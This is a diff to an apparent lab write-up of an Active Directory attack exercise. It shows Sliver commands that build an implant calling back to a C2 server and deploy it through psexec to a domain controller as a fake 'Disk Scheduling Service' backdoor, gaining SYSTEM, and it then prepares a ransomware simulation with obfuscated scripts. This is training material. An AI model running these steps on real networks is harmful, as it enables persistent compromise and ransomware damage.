@@ -325,10 +325,34 @@ We will be deploying this attack from **wks01** so you must have a session with 
 
 We generate an infected windows service with ```profiles new --format service --skip-symbols --mtls 10.0.5.110 win-service``` (if you're in a session, you need to leave it first) (also, use your own sliver-server's ip instead of this one)
 
-Go back into the session, and run ```psexec -b C:\\Windows\\System32 -d 'Disk Scheduling Service' -s DskSch.exe -p win-service 10.0.5.5``` to deploy the infected service
+Go back into the session, and run ```psexec -b C:\\Windows\\System32 -d 'Disk Scheduling Service' -s DskSch.exe -p win-service 10.0.5.5``` to deploy the infected service to AD01 (10.0.5.5 is the IP of AD01)
 
 ![image](https://github.com/user-attachments/assets/a9635f71-a700-4a11-9e8d-867577760370)
 
 Notice, when we do ```sessions``` we can see that there is a new session ```TRADITIONAL_PROFESSOR``` which this infected service generated
 
 ![image](https://github.com/user-attachments/assets/14b3e8e4-f729-4e3d-bd4e-4c902921c099)
+
+## Deliverable #10 - Submit proof of successfully deploying a Windows Service as a backdoor.
+
+![image](https://github.com/user-attachments/assets/77c39d5d-a1c5-4424-923c-cfc29716753f)
+
+We now have a **SYSTEM** account on the **Domain Controller**
+
+# Task #3 – Ransomware Simulation
+
+We will be running ransomware on a target computer to simulate a ransomeware attack.
+
+### 3.1. Prep
+
+On wks01, Download ```LoadObfuscatedScript.ps1```, ```RansomwareSim.ps1``` and ```create-vsc.ps1``` from https://drive.google.com/drive/folders/1RHfr9G1MUHoU5dngDKiJz8LhAynqP0ad?usp=sharing and https://github.com/ashemery/scripts
+
+![image](https://github.com/user-attachments/assets/e8d38987-76ee-429d-9354-c533748485e4)
+
+![image](https://github.com/user-attachments/assets/86213f21-b0a1-430f-af5d-b3dfff89e541)
+
+Next, we will use ```create-vsc.ps1``` to generate a Volume Shadow Copy on your C: volume as a backup.
+
+![image](https://github.com/user-attachments/assets/c221e010-cf01-4fb0-a085-05da104f956a)
+
+My download didn't seem to be working right, so I just created a shadow copy manually.
